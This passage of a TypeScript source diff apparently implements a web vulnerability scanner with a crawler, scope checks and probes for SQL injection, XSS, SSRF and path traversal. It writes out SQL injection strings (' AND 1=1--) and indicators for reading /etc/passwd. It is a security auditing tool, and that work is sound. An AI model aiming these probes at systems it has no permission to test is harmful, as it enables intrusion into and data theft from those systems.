+   652→   652→      raw: h,
+   653→   653→    };
+   654→   654→  }
+   655→   655→
+   656→   656→  static parseCookies(headers: Record<string, string>): CookieDefinition[] {
+   657→   657→    const cookies: CookieDefinition[] = [];
+   658→   658→    const setCookieHeaders = headers['set-cookie'];
+   659→   659→
+   660→   660→    if (!setCookieHeaders) return cookies;
+   661→   661→
+   662→   662→    const cookieArray = Array.isArray(setCookieHeaders) ? setCookieHeaders : [setCookieHeaders];
+   663→   663→
+   664→   664→    for (const cookieStr of cookieArray) {
+   665→   665→      const parts = cookieStr.split(';');
+   666→   666→      const [nameValue, ...attrs] = parts;
+   667→   667→      const [name, value] = nameValue.split('=');
+   668→   668→
+   669→   669→      const cookie: CookieDefinition = {
+   670→   670→        name: name?.trim(),
+   671→   671→        value: value?.trim(),
+   672→   672→        httpOnly: attrs.some(a => a.trim().toLowerCase() === 'httponly'),
+   673→   673→        secure: attrs.some(a => a.trim().toLowerCase() === 'secure'),
+   674→   674→        sameSite: attrs.find(a => a.trim().toLowerCase().startsWith('samesite'))
+   675→   675→          ?.split('=')[1]?.trim() || 'None',
+   676→   676→      };
+   677→   677→
+   678→   678→      cookies.push(cookie);
+   679→   679→    }
+   680→   680→
+   681→   681→    return cookies;
+   682→   682→  }
+   683→   683→
+   684→   684→  private static resolveUrl(url: string, base: string): string {
+   685→   685→    try {
+   686→   686→      return new URL(url, base).href;
+   687→   687→    } catch {
+   688→   688→      return url;
+   689→   689→    }
+   690→   690→  }
+   691→   691→}
+   692→   692→
+   693→   693→// ============================================================================
+   694→   694→// MAIN WEB SCANNER CLASS
+   695→   695→// ============================================================================
+   696→   696→
+   697→   697→export class NativeWebScanner extends EventEmitter {
+   698→   698→  private config: Required<WebScanConfig>;
+   699→   699→  private httpClient: NativeHttpClient;
+   700→   700→  private isRunning: boolean = false;
+   701→   701→  private isCancelled: boolean = false;
+   702→   702→  private visitedUrls: Set<string> = new Set();
+   703→   703→  private findings: VulnerabilityFinding[] = [];
+   704→   704→  private crawlResults: Map<string, CrawlResult> = new Map();
+   705→   705→
+   706→   706→  constructor(config: WebScanConfig = {}) {
+   707→   707→    super();
+   708→   708→    this.config = {
+   709→   709→      maxUrls: config.maxUrls ?? 100,
+   710→   710→      maxDepth: config.maxDepth ?? 3,
+   711→   711→      timeout: config.timeout ?? 15000,
+   712→   712→      delay: config.delay ?? 100,
+   713→   713→      followRedirects: config.followRedirects ?? true,
+   714→   714→      userAgent: config.userAgent ?? 'SecAuditBot/1.0 (Security Audit Platform)',
+   715→   715→      enableSqli: config.enableSqli ?? true,
+   716→   716→      enableXss: config.enableXss ?? true,
+   717→   717→      enableSsrf: config.enableSsrf ?? true,
+   718→   718→      enablePathTraversal: config.enablePathTraversal ?? true,
+   719→   719→      enableHeaderAnalysis: config.enableHeaderAnalysis ?? true,
+   720→   720→      cookies: config.cookies ?? {},
+   721→   721→      scope: config.scope ?? {},
+   722→   722→    };
+   723→   723→
+   724→   724→    this.httpClient = new NativeHttpClient(this.config.timeout);
+   725→   725→  }
+   726→   726→
+   727→   727→  /**
+   728→   728→   * Generate unique finding ID
+   729→   729→   */
+   730→   730→  private generateId(): string {
+   731→   731→    return `vuln-${Date.now()}-${Math.random().toString(36).substr(2, 9)}`;
+   732→   732→  }
+   733→   733→
+   734→   734→  /**
+   735→   735→   * Check if URL is within scope
+   736→   736→   */
+   737→   737→  private isInScope(url: string): boolean {
+   738→   738→    try {
+   739→   739→      const parsedUrl = new URL(url);
+   740→   740→      const hostname = parsedUrl.hostname;
+   741→   741→
+   742→   742→      // Check allowed domains
+   743→   743→      if (this.config.scope.allowedDomains?.length) {
+   744→   744→        const allowed = this.config.scope.allowedDomains.some(
+   745→   745→          domain => hostname === domain || hostname.endsWith(`.${domain}`)
+   746→   746→        );
+   747→   747→        if (!allowed) return false;
+   748→   748→      }
+   749→   749→
+   750→   750→      // Check excluded paths
+   751→   751→      if (this.config.scope.excludedPaths?.length) {
+   752→   752→        const excluded = this.config.scope.excludedPaths.some(
+   753→   753→          path => parsedUrl.pathname.startsWith(path)
+   754→   754→        );
+   755→   755→        if (excluded) return false;
+   756→   756→      }
+   757→   757→
+   758→   758→      return true;
+   759→   759→    } catch {
+   760→   760→      return false;
+   761→   761→    }
+   762→   762→  }
+   763→   763→
+   764→   764→  /**
+   765→   765→   * Crawl a single URL and extract information
+   766→   766→   */
+   767→   767→  private async crawlUrl(url: string, depth: number = 0): Promise<CrawlResult | null> {
+   768→   768→    if (this.isCancelled || !this.isInScope(url) || this.visitedUrls.has(url)) {
+   769→   769→      return null;
+   770→   770→    }
+   771→   771→
+   772→   772→    this.visitedUrls.add(url);
+   773→   773→    this.emit('crawl-start', { url, depth });
+   774→   774→
+   775→   775→    try {
+   776→   776→      const response = await this.httpClient.get(url);
+   777→   777→
+   778→   778→      const result: CrawlResult = {
+   779→   779→        url,
+   780→   780→        statusCode: response.status,
+   781→   781→        contentType: response.headers['content-type'] || '',
+   782→   782→        links: [],
+   783→   783→        forms: [],
+   784→   784→        parameters: [],
+   785→   785→        technologies: [],
+   786→   786→        securityHeaders: {} as SecurityHeaders,
+   787→   787→        cookies: [],
+   788→   788→      };
+   789→   789→
+   790→   790→      // Only parse HTML responses
+   791→   791→      if (response.headers['content-type']?.includes('text/html')) {
+   792→   792→        result.links = LightweightHtmlParser.parseLinks(response.body, url);
+   793→   793→        result.forms = LightweightHtmlParser.parseForms(response.body, url);
+   794→   794→        result.parameters = LightweightHtmlParser.extractParameters(url);
+   795→   795→        result.technologies = LightweightHtmlParser.detectTechnologies(response.headers, response.body);
+   796→   796→      }
+   797→   797→
+   798→   798→      result.securityHeaders = LightweightHtmlParser.analyzeSecurityHeaders(response.headers);
+   799→   799→      result.cookies = LightweightHtmlParser.parseCookies(response.headers);
+   800→   800→
+   801→   801→      this.crawlResults.set(url, result);
+   802→   802→      this.emit('crawl-complete', result);
+   803→   803→
+   804→   804→      return result;
+   805→   805→
+   806→   806→    } catch (error) {
+   807→   807→      this.emit('crawl-error', { url, error });
+   808→   808→      return null;
+   809→   809→    }
+   810→   810→  }
+   811→   811→
+   812→   812→  /**
+   813→   813→   * Recursive crawl with depth control
+   814→   814→   */
+   815→   815→  private async crawlRecursive(startUrl: string): Promise<void> {
+   816→   816→    const queue: Array<{ url: string; depth: number }> = [{ url: startUrl, depth: 0 }];
+   817→   817→
+   818→   818→    while (queue.length > 0 && !this.isCancelled && this.visitedUrls.size < this.config.maxUrls) {
+   819→   819→      const { url, depth } = queue.shift()!;
+   820→   820→
+   821→   821→      if (depth > this.config.maxDepth) continue;
+   822→   822→
+   823→   823→      const result = await this.crawlUrl(url, depth);
+   824→   824→      
+   825→   825→      if (result && depth < this.config.maxDepth) {
+   826→   826→        // Add discovered links to queue
+   827→   827→        for (const link of result.links.slice(0, 20)) { // Limit links per page
+   828→   828→          if (!this.visitedUrls.has(link) && this.isInScope(link)) {
+   829→   829→            queue.push({ url: link, depth: depth + 1 });
+   830→   830→          }
+   831→   831→        }
+   832→   832→      }
+   833→   833→
+   834→   834→      // Add delay between requests
+   835→   835→      if (queue.length > 0 && this.config.delay > 0) {
+   836→   836→        await new Promise(r => setTimeout(r, this.config.delay));
+   837→   837→      }
+   838→   838→
+   839→   839→      this.emit('crawl-progress', {
+   840→   840→        visited: this.visitedUrls.size,
+   841→   841→        maxUrls: this.config.maxUrls,
+   842→   842→        currentUrl: url,
+   843→   843→      });
+   844→   844→    }
+   845→   845→  }
+   846→   846→
+   847→   847→  // ==========================================================================
+   848→   848→  // VULNERABILITY DETECTION METHODS
+   849→   849→  // ==========================================================================
+   850→   850→
+   851→   851→  /**
+   852→   852→   * Test for SQL Injection vulnerabilities
+   853→   853→   */
+   854→   854→  private async testSqlInjection(url: string, param: string): Promise<VulnerabilityFinding[]> {
+   855→   855→    const findings: VulnerabilityFinding[] = [];
+   856→   856→    
+   857→   857→    if (!this.config.enableSqli) return findings;
+   858→   858→
+   859→   859→    try {
+   860→   860→      const parsedUrl = new URL(url);
+   861→   861→      const originalValue = parsedUrl.searchParams.get(param) || '';
+   862→   862→
+   863→   863→      for (const { payload, type, severity } of SQLI_PAYLOADS) {
+   864→   864→        if (this.isCancelled) break;
+   865→   865→
+   866→   866→        parsedUrl.searchParams.set(param, payload);
+   867→   867→        const testUrl = parsedUrl.toString();
+   868→   868→
+   869→   869→        const startTime = Date.now();
+   870→   870→        let response: HttpResponse;
+   871→   871→
+   872→   872→        // For time-based, measure response time
+   873→   873→        if (type === 'time') {
+   874→   874→          response = await this.httpClient.request(testUrl);
+   875→   875→          const elapsed = Date.now() - startTime;
+   876→   876→          
+   877→   877→          // If response took significantly longer than normal (>3 seconds), likely vulnerable
+   878→   878→          if (elapsed >= 4000) {
+   879→   879→            findings.push({
+   880→   880→              id: this.generateId(),
+   881→   881→              type: `sqli_${type}`,
+   882→   882→              severity,
+   883→   883→              title: `Time-Based SQL Injection in '${param}'`,
+   884→   884→              description: `Time-based SQL injection detected. The server responded in ${elapsed}ms when injected with time-delay payload, indicating the injection was executed.`,
+   885→   885→              url,
+   886→   886→              parameter: param,
+   887→   887→              httpMethod: 'GET',
+   888→   888→              payload,
+   889→   889→              evidence: `Response time: ${elapsed}ms (baseline ~${this.config.timeout}ms)`,
+   890→   890→              requestDetails: { url: testUrl, method: 'GET', headers: {} },
+   891→   891→              responseSnippet: `Status: ${response.status}, Time: ${elapsed}ms`,
+   892→   892→              confidence: 0.85,
+   893→   893→              cweId: 'CWE-89',
+   894→   894→              owaspCategory: 'A03:2021-Injection',
+   895→   895→              remediation: 'Use parameterized queries or prepared statements. Validate and sanitize all user inputs.',
+   896→   896→              references: ['https://owasp.org/www-community/attacks/SQL_Injection'],
+   897→   897→              verified: true,
+   898→   898→              falsePositiveRisk: 'low',
+   899→   899→              timestamp: new Date(),
+   900→   900→            });
+   901→   901→          }
+   902→   902→        } else {
+   903→   903→          response = await this.httpClient.request(testUrl);
+   904→   904→          
+   905→   905→          // Check for SQL error messages in response
+   906→   906→          for (const pattern of SQL_ERROR_PATTERNS) {
+   907→   907→            if (pattern.test(response.body)) {
+   908→   908→              findings.push({
+   909→   909→                id: this.generateId(),
+   910→   910→                type: `sqli_${type}`,
+   911→   911→                severity,
+   912→   912→                title: `${type.charAt(0).toUpperCase() + type.slice(1)} SQL Injection in '${param}'`,
+   913→   913→                description: `SQL injection vulnerability detected via ${type}-based technique. Database error message leaked in response.`,
+   914→   914→                url,
+   915→   915→                parameter: param,
+   916→   916→                httpMethod: 'GET',
+   917→   917→                payload,
+   918→   918→                evidence: response.body.substring(0, 500),
+   919→   919→                requestDetails: { url: testUrl, method: 'GET', headers: {} },
+   920→   920→                responseSnippet: response.body.substring(0, 500),
+   921→   921→                confidence: type === 'error' ? 0.95 : 0.75,
+   922→   922→                cvssScore: severity === 'critical' ? 9.8 : 7.5,
+   923→   923→                cweId: 'CWE-89',
+   924→   924→                owaspCategory: 'A03:2021-Injection',
+   925→   925→                remediation: 'Implement parameterized queries. Use ORM frameworks. Apply input validation.',
+   926→   926→                references: ['https://owasp.org/www-community/attacks/SQL_Injection', 'https://cwe.mitre.org/data/definitions/89.html'],
+   927→   927→                verified: type === 'error',
+   928→   928→                falsePositiveRisk: type === 'error' ? 'low' : 'medium',
+   929→   929→                timestamp: new Date(),
+   930→   930→              });
+   931→   931→              
+   932→   932→              break; // One finding per payload is enough
+   933→   933→            }
+   934→   934→          }
+   935→   935→
+   936→   936→          // For boolean-based, compare response sizes
+   937→   937→          if (type === 'boolean' && findings.length === 0) {
+   938→   938→            // Get baseline response
+   939→   939→            const baseline = await this.httpClient.get(url);
+   940→   940→            
+   941→   941→            // Test TRUE condition
+   942→   942→            const trueUrl = new URL(url);
+   943→   943→            trueUrl.searchParams.set(param, `${originalValue}' AND 1=1--`);
+   944→   944→            const trueResp = await this.httpClient.get(trueUrl.toString());
+   945→   945→            
+   946→   946→            // Test FALSE condition
+   947→   947→            const falseUrl = new URL(url);
+   948→   948→            falseUrl.searchParams.set(param, `${originalValue}' AND 1=2--`);
+   949→   949→            const falseResp = await this.httpClient.get(falseUrl.toString());
+   950→   950→
+   951→   951→            // If responses differ significantly, might be injectable
+   952→   952→            const sizeDiff = Math.abs(trueResp.body.length - falseResp.body.length);
+   953→   953→            if (sizeDiff > 100) {
+   954→   954→              findings.push({
+   955→   955→                id: this.generateId(),
+   956→   956→                type: 'sqli_boolean',
+   957→   957→                severity: 'high',
+   958→   958→                title: `Boolean-Based Blind SQL Injection in '${param}'`,
+   959→   959→                description: 'Potential blind SQL injection detected. Different responses observed for TRUE vs FALSE conditions.',
+   960→   960→                url,
+   961→   961→                parameter: param,
+   962→   962→                httpMethod: 'GET',
+   963→   963→                payload,
+   964→   964→                evidence: `TRUE response size: ${trueResp.body.length}, FALSE response size: ${falseResp.body.length}`,
+   965→   965→                requestDetails: { url: testUrl, method: 'GET', headers: {} },
+   966→   966→                responseSnippet: `Size difference: ${sizeDiff} bytes`,
+   967→   967→                confidence: 0.65,
+   968→   968→                cweId: 'CWE-89',
+   969→   969→                owaspCategory: 'A03:2021-Injection',
+   970→   970→                remediation: 'Use parameterized queries. Implement WAF rules.',
+   971→   971→                verified: false,
+   972→   972→                falsePositiveRisk: 'high',
+   973→   973→                timestamp: new Date(),
+   974→   974→              });
+   975→   975→            }
+   976→   976→          }
+   977→   977→        }
+   978→   978→
+   979→   979→        // Add delay between requests
+   980→   980→        if (this.config.delay > 0) {
+   981→   981→          await new Promise(r => setTimeout(r, this.config.delay));
+   982→   982→        }
+   983→   983→      }
+   984→   984→
+   985→   985→      // Restore original value
+   986→   986→      parsedUrl.searchParams.set(param, originalValue);
+   987→   987→
+   988→   988→    } catch (error) {
+   989→   989→      this.emit('scan-error', { url, param, error, phase: 'sqli' });
+   990→   990→    }
+   991→   991→
+   992→   992→    return findings;
+   993→   993→  }
+   994→   994→
+   995→   995→  /**
+   996→   996→   * Test for Cross-Site Scripting (XSS) vulnerabilities
+   997→   997→   */
+   998→   998→  private async testXss(url: string, param: string): Promise<VulnerabilityFinding[]> {
+   999→   999→    const findings: VulnerabilityFinding[] = [];
+  1000→  1000→    
+  1001→  1001→    if (!this.config.enableXss) return findings;
+  1002→  1002→
+  1003→  1003→    try {
+  1004→  1004→      const parsedUrl = new URL(url);
+  1005→  1005→      const originalValue = parsedUrl.searchParams.get(param) || '';
+  1006→  1006→
+  1007→  1007→      for (const { payload, type, severity } of XSS_PAYLOADS) {
+  1008→  1008→        if (this.isCancelled) break;
+  1009→  1009→
+  1010→  1010→        parsedUrl.searchParams.set(param, payload);
+  1011→  1011→        const testUrl = parsedUrl.toString();
+  1012→  1012→
+  1013→  1013→        const response = await this.httpClient.get(testUrl);
+  1014→  1014→
+  1015→  1015→        // Check if payload is reflected in response without proper encoding
+  1016→  1016→        const encodedPayload = encodeURIComponent(payload);
+  1017→  1017→        const decodedPayload = decodeURIComponent(payload);
+  1018→  1018→        
+  1019→  1019→        // Look for unescaped reflection of our payload
+  1020→  1020→        if (
+  1021→  1021→          response.body.includes(payload.replace('<script>', '&lt;script&gt;').substring(0, 20)) ||
+  1022→  1022→          response.body.includes(decodedPayload.substring(0, 20))
+  1023→  1023→        ) {
+  1024→  1024→          // Verify it's actually executable (not inside quotes or properly escaped)
+  1025→  1025→          const escapedPayload = payload.substring(0, 15).replace(/[.*+?^${}()|[\]\\]/g, '\\$&');
+  1026→  1026→          const contextPatterns = [
+  1027→  1027→            new RegExp(payload.replace(/[.*+?^${}()|[\]\\]/g, '\\$&').substring(0, 30), 'i'),
+  1028→  1028→            new RegExp('>[^<]*' + escapedPayload, 'i'),
+  1029→  1029→          ];
+  1030→  1030→
+  1031→  1031→          let isExecutable = false;
+  1032→  1032→          for (const pattern of contextPatterns) {
+  1033→  1033→            if (pattern.test(response.body)) {
+  1034→  1034→              isExecutable = true;
+  1035→  1035→              break;
+  1036→  1036→            }
+  1037→  1037→          }
+  1038→  1038→
+  1039→  1039→          // Also check for event handlers that survived
+  1040→  1040→          for (const xssPattern of XSS_INDICATORS) {
+  1041→  1041→            if (xssPattern.test(response.body)) {
+  1042→  1042→              isExecutable = true;
+  1043→  1043→              break;
+  1044→  1044→            }
+  1045→  1045→          }
+  1046→  1046→
+  1047→  1047→          if (isExecutable) {
+  1048→  1048→            findings.push({
+  1049→  1049→              id: this.generateId(),
+  1050→  1050→              type: `xss_${type}`,
+  1051→  1051→              severity,
+  1052→  1052→              title: `${type.charAt(0).toUpperCase() + type.slice(1)} XSS in '${param}'`,
+  1053→  1053→              description: `Cross-Site Scripting (XSS) vulnerability detected. User-supplied input is being reflected in the response without proper output encoding.`,
+  1054→  1054→              url,
+  1055→  1055→              parameter: param,
+  1056→  1056→              httpMethod: 'GET',
+  1057→  1057→              payload,
+  1058→  1058→              evidence: this.extractEvidence(response.body, payload),
+  1059→  1059→              requestDetails: { url: testUrl, method: 'GET', headers: {} },
+  1060→  1060→              responseSnippet: response.body.substring(0, 800),
+  1061→  1061→              confidence: 0.85,
+  1062→  1062→              cvssScore: severity === 'high' ? 7.5 : 6.1,
+  1063→  1063→              cweId: 'CWE-79',
+  1064→  1064→              owaspCategory: 'A03:2021-Injection',
+  1065→  1065→              remediation: 'Implement Context-Aware Output Encoding. Use Content-Security-Policy headers. Validate and sanitize user input.',
+  1066→  1066→              references: ['https://owasp.org/www-community/attacks/xss/', 'https://cheatsheetseries.owasp.org/cheatsheets/Cross_Scripting_Prevention_Cheat_Sheet.html'],
+  1067→  1067→              verified: false,
+  1068→  1068→              falsePositiveRisk: 'medium',
+  1069→  1069→              timestamp: new Date(),
+  1070→  1070→            });
+  1071→  1071→          }
+  1072→  1072→        }
+  1073→  1073→
+  1074→  1074→        if (this.config.delay > 0) {
+  1075→  1075→          await new Promise(r => setTimeout(r, this.config.delay));
+  1076→  1076→        }
+  1077→  1077→      }
+  1078→  1078→
+  1079→  1079→      parsedUrl.searchParams.set(param, originalValue);
+  1080→  1080→
+  1081→  1081→    } catch (error) {
+  1082→  1082→      this.emit('scan-error', { url, param, error, phase: 'xss' });
+  1083→  1083→    }
+  1084→  1084→
+  1085→  1085→    return findings;
+  1086→  1086→  }
+  1087→  1087→
+  1088→  1088→  /**
+  1089→  1089→   * Test for Server-Side Request Forgery (SSRF)
+  1090→  1090→   */
+  1091→  1091→  private async testSsrf(url: string, param: string): Promise<VulnerabilityFinding[]> {
+  1092→  1092→    const findings: VulnerabilityFinding[] = [];
+  1093→  1093→    
+  1094→  1094→    if (!this.config.enableSsrf) return findings;
+  1095→  1095→
+  1096→  1096→    try {
+  1097→  1097→      const parsedUrl = new URL(url);
+  1098→  1098→      const originalValue = parsedUrl.searchParams.get(param) || '';
+  1099→  1099→
+  1100→  1100→      for (const { payload, indicator, severity } of SSRF_PAYLOADS) {
+  1101→  1101→        if (this.isCancelled) break;
+  1102→  1102→
+  1103→  1103→        parsedUrl.searchParams.set(param, payload);
+  1104→  1104→        const testUrl = parsedUrl.toString();
+  1105→  1105→
+  1106→  1106→        const response = await this.httpClient.get(testUrl);
+  1107→  1107→
+  1108→  1108→        // Check for indicators of successful SSRF
+  1109→  1109→        if (
+  1110→  1110→          response.body.toLowerCase().includes(indicator.toLowerCase()) ||
+  1111→  1111→          response.headers.location?.includes(indicator) ||
+  1112→  1112→          (indicator === 'meta-data' && (response.status === 200 || response.status === 403 || response.status === 404))
+  1113→  1113→        ) {
+  1114→  1114→          findings.push({
+  1115→  1115→            id: this.generateId(),
+  1116→  1116→            type: 'ssrf',
+  1117→  1117→            severity,
+  1118→  1118→            title: `Server-Side Request Forgery (SSRF) in '${param}'`,
+  1119→  1119→            description: 'Server-Side Request Forgery vulnerability detected. The application can be manipulated into making requests to internal services or cloud metadata endpoints.',
+  1120→  1120→            url,
+  1121→  1121→            parameter: param,
+  1122→  1122→            httpMethod: 'GET',
+  1123→  1123→            payload,
+  1124→  1124→            evidence: this.extractEvidence(response.body, indicator),
+  1125→  1125→            requestDetails: { url: testUrl, method: 'GET', headers: {} },
+  1126→  1126→            responseSnippet: response.body.substring(0, 500),
+  1127→  1127→            confidence: indicator.includes('metadata') ? 0.95 : 0.8,
+  1128→  1128→            cvssScore: severity === 'critical' ? 9.2 : 7.5,
+  1129→  1129→            cweId: 'CWE-918',
+  1130→  1130→            owaspCategory: 'A10:2021-Server-Side Request Forgery',
+  1131→  1131→            remediation: 'Validate and sanitize all user-supplied URLs. Use allowlists for permitted domains/IPs. Block requests to internal IP ranges.',
+  1132→  1132→            references: ['https://portswigger.net/web-security/ssrf', 'https://cwe.mitre.org/data/definitions/918.html'],
+  1133→  1133→            verified: indicator.includes('metadata'),
+  1134→  1134→            falsePositiveRisk: indicator.includes('metadata') ? 'low' : 'medium',
+  1135→  1135→            timestamp: new Date(),
+  1136→  1136→          });
+  1137→  1137→        }
+  1138→  1138→
+  1139→  1139→        if (this.config.delay > 0) {
+  1140→  1140→          await new Promise(r => setTimeout(r, this.config.delay));
+  1141→  1141→        }
+  1142→  1142→      }
+  1143→  1143→
+  1144→  1144→      parsedUrl.searchParams.set(param, originalValue);
+  1145→  1145→
+  1146→  1146→    } catch (error) {
+  1147→  1147→      this.emit('scan-error', { url, param, error, phase: 'ssrf' });
+  1148→  1148→    }
+  1149→  1149→
+  1150→  1150→    return findings;
+  1151→  1151→  }
+  1152→  1152→
+  1153→  1153→  /**
+  1154→  1154→   * Test for Path Traversal / Local File Inclusion
+  1155→  1155→   */
+  1156→  1156→  private async testPathTraversal(url: string, param: string): Promise<VulnerabilityFinding[]> {
+  1157→  1157→    const findings: VulnerabilityFinding[] = [];
+  1158→  1158→    
+  1159→  1159→    if (!this.config.enablePathTraversal) return findings;
+  1160→  1160→
+  1161→  1161→    try {
+  1162→  1162→      const parsedUrl = new URL(url);
+  1163→  1163→      const originalValue = parsedUrl.searchParams.get(param) || '';
+  1164→  1164→
+  1165→  1165→      for (const { payload, indicator, severity } of PATH_TRAVERSAL_PAYLOADS) {
+  1166→  1166→        if (this.isCancelled) break;
+  1167→  1167→
+  1168→  1168→        parsedUrl.searchParams.set(param, payload);
+  1169→  1169→        const testUrl = parsedUrl.toString();
+  1170→  1170→
+  1171→  1171→        const response = await this.httpClient.get(testUrl);
+  1172→  1172→
+  1173→  1173→        // Check for file content indicators
+  1174→  1174→        if (
+  1175→  1175→          response.body.includes(indicator) ||
+  1176→  1176→          response.body.includes('root:x:0:0:') ||
+  1177→  1177→          response.body.includes('[fonts]') ||
+  1178→  1178→          response.body.includes('uid=') ||
+  1179→  1179→          (indicator === 'base64' && response.body.match(/^[A-Za-z0-9+/]{20,}={0,2}$/))
+  1180→  1180→        ) {
+  1181→  1181→          findings.push({
+  1182→  1182→            id: this.generateId(),
+  1183→  1183→            type: indicator.includes('file') || payload.includes('/etc/') ? 'lfi' : 'path_traversal',
+  1184→  1184→            severity,
+  1185→  1185→            title: `${payload.includes('php://') ? 'PHP Wrapper ' : ''}${indicator.includes('root') ? 'Local File Inclusion (LFI)' : 'Path Traversal'} in '${param}'`,
+  1186→  1186→            description: `File inclusion vulnerability detected. Application allows reading arbitrary files through path traversal or PHP wrapper exploitation.`,
+  1187→  1187→            url,
+  1188→  1188→            parameter: param,
+  1189→  1189→            httpMethod: 'GET',
+  1190→  1190→            payload,
+  1191→  1191→            evidence: this.extractEvidence(response.body, indicator),
+  1192→  1192→            requestDetails: { url: testUrl, method: 'GET', headers: {} },
+  1193→  1193→            responseSnippet: response.body.substring(0, 600),
+  1194→  1194→            confidence: response.body.includes('root:') ? 0.98 : 0.8,
+  1195→  1195→            cvssScore: severity === 'critical' ? 7.5 : 5.5,
+  1196→  1196→            cweId: payload.includes('php://') ? 'CWE-98' : 'CWE-22',
+  1197→  1197→            owaspCategory: 'A01:2021-Broken Access Control',
+  1198→  1198→            remediation: 'Do not use user input directly in file paths. Use a whitelist of permitted files. Sanitize path separators.',
+  1199→  1199→            references: ['https://portswigger.net/web-security/file-path-traversal', 'https://cwe.mitre.org/data/definitions/22.html'],
+  1200→  1200→            verified: response.body.includes('root:') || response.body.includes('uid='),
+  1201→  1201→            falsePositiveRisk: response.body.includes('root:') ? 'low' : 'medium',
+  1202→  1202→            timestamp: new Date(),
+  1203→  1203→          });
+  1204→  1204→        }
+  1205→  1205→
+  1206→  1206→        if (this.config.delay > 0) {
+  1207→  1207→          await new Promise(r => setTimeout(r, this.config.delay));
+  1208→  1208→        }
+  1209→  1209→      }
+  1210→  1210→
+  1211→  1211→      parsedUrl.searchParams.set(param, originalValue);
+  1212→  1212→
+  1213→  1213→    } catch (error) {
+  1214→  1214→      this.emit('scan-error', { url, param, error, phase: 'path_traversal' });
+  1215→  1215→    }
+  1216→  1216→
+  1217→  1217→    return findings;
+  1218→  1218→  }
+  1219→  1219→
+  1220→  1220→  /**
+  1221→  1221→   * Analyze missing security headers
+  1222→  1222→   */
+  1223→  1223→  private analyzeSecurityHeaders(url: string, headers: SecurityHeaders): VulnerabilityFinding[] {
+  1224→  1224→    const findings: VulnerabilityFinding[] = [];
+  1225→  1225→    
+  1226→  1226→    if (!this.config.enableHeaderAnalysis) return findings;
+  1227→  1227→
+  1228→  1228→    const headerFindings: Array<{ header: string; severity: Severity; cwe: string; desc: string }> = [
+  1229→  1229→      { header: 'strict-transport-security', severity: 'medium', cwe: 'CWE-319', desc: 'HSTS header not set. This allows protocol downgrade attacks.' },
+  1230→  1230→      { header: 'x-content-type-options', severity: 'low', cwe: 'CWE-16', desc: 'Missing X-Content-Type-Options header. MIME sniffing may be enabled.' },
+  1231→  1231→      { header: 'x-frame-options', severity: 'medium', cwe: 'CWE-1021', desc: 'Missing X-Frame-Options header. Page can be embedded in iframes (clickjacking risk).' },
+  1232→  1232→      { header: 'content-security-policy', severity: 'high', cwe: 'CWE-1021', desc: 'Missing Content-Security-Policy header. No protection against XSS and data injection attacks.' },
+  1233→  1233→      { header: 'referrer-policy', severity: 'low', cwe: 'CWE-200', desc: 'Missing Referrer-Policy header. Full referrer may be leaked on navigation.' },
+  1234→  1234→      { header: 'permissions-policy', severity: 'low', cwe: 'CWE-1021', desc: 'Missing Permissions-Policy header. Browser features cannot be restricted.' },
+  1235→  1235→    ];
+  1236→  1236→
+  1237→  1237→    for (const { header, severity, cwe, desc } of headerFindings) {
+  1238→  1238→      if (!(headers as any)[header]) {
+  1239→  1239→        findings.push({
+  1240→  1240→          id: this.generateId(),
+  1241→  1241→          type: 'missing_header',
+  1242→  1242→          severity,
+  1243→  1243→          title: `Missing Security Header: ${header}`,
+  1244→  1244→          description: desc,
+  1245→  1245→          url,
+  1246→  1246→          httpMethod: 'GET',
+  1247→  1247→          payload: '',
+  1248→  1248→          evidence: `Header '${header}' not found in response`,
+  1249→  1249→          requestDetails: { url, method: 'GET', headers: {} },
+  1250→  1250→          responseSnippet: JSON.stringify(headers.raw),
+  1251→  1251→          confidence: 1.0,
+  1252→  1252→          cweId: cwe,
+  1253→  1253→          owaspCategory: 'A05:2021-Security Misconfiguration',
+  1254→  1254→          remediation: `Add the ${header} header to all responses. See OWASP secure headers reference.`,
+  1255→  1255→          references: [`https://owasp.org/www-project/secure-headers/`],
+  1256→  1256→          verified: true,
+  1257→  1257→          falsePositiveRisk: 'none',
+  1258→  1258→          timestamp: new Date(),
+  1259→  1259→        });
+  1260→  1260→      }
+  1261→  1261→    }
+  1262→  1262→
+  1263→  1263→    return findings;
+  1264→  1264→  }
+  1265→  1265→
+  1266→  1266→  /**
+  1267→  1267→   * Extract evidence snippet around matched text
+  1268→  1268→   */
+  1269→  1269→  private extractEvidence(body: string, searchTerm: string, contextLength: number = 200): string {
+  1270→  1270→    const index = body.toLowerCase().search(searchTerm.toLowerCase());
+  1271→  1271→    if (index === -1) return body.substring(0, contextLength);
+  1272→  1272→    
+  1273→  1273→    const start = Math.max(0, index - contextLength / 2);
+  1274→  1274→    const end = Math.min(body.length, index + searchTerm.length + contextLength / 2);
+  1275→  1275→    
+  1276→  1276→    return `...${body.substring(start, end)}...`;
+  1277→  1277→  }
+  1278→  1278→
+  1279→  1279→  // ==========================================================================
+  1280→  1280→  // PUBLIC API METHODS
+  1281→  1281→  // ==========================================================================
+  1282→  1282→
+  1283→  1283→  /**
+  1284→  1284→   * Run full web vulnerability scan
+  1285→  1285→   */
+  1286→  1286→  public async scan(targetUrl: string): Promise<{
+  1287→  1287→    findings: VulnerabilityFinding[];
+  1288→  1288→    crawlData: CrawlResult[];
+  1289→  1289→    summary: {
+  1290→  1290→      totalUrls: number;
+  1291→  1291→      totalFindings: number;
+  1292→  1292→      criticalCount: number;
+  1293→  1293→      highCount: number;
+  1294→  1294→      mediumCount: number;
+  1295→  1295→      lowCount: number;
+  1296→  1296→      infoCount: number;
+  1297→  1297→    };
+  1298→  1298→  }> {
+  1299→  1299→    this.isRunning = true;
+  1300→  1300→    this.isCancelled = false;
+  1301→  1301→    this.findings = [];
+  1302→  1302→    this.visitedUrls.clear();
+  1303→  1303→    this.crawlResults.clear();
+  1304→  1304→
+  1305→  1305→    this.emit('scan-start', { target: targetUrl, timestamp: new Date() });
+  1306→  1306→
+  1307→  1307→    try {
+  1308→  1308→      // Phase 1: Crawl the target
+  1309→  1309→      this.emit('phase-change', { phase: 'crawling', message: 'Discovering pages and endpoints...' });
+  1310→  1310→      await this.crawlRecursive(targetUrl);
+  1311→  1311→
+  1312→  1312→      // Phase 2: Test discovered parameters
+  1313→  1313→      this.emit('phase-change', { phase: 'scanning', message: 'Testing for vulnerabilities...' });
+  1314→  1314→      
+  1315→  1315→      for (const [url, crawlResult] of this.crawlResults) {
+  1316→  1316→        if (this.isCancelled) break;
+  1317→  1317→
+  1318→  1318→        // Test query parameters
+  1319→  1319→        for (const param of crawlResult.parameters) {
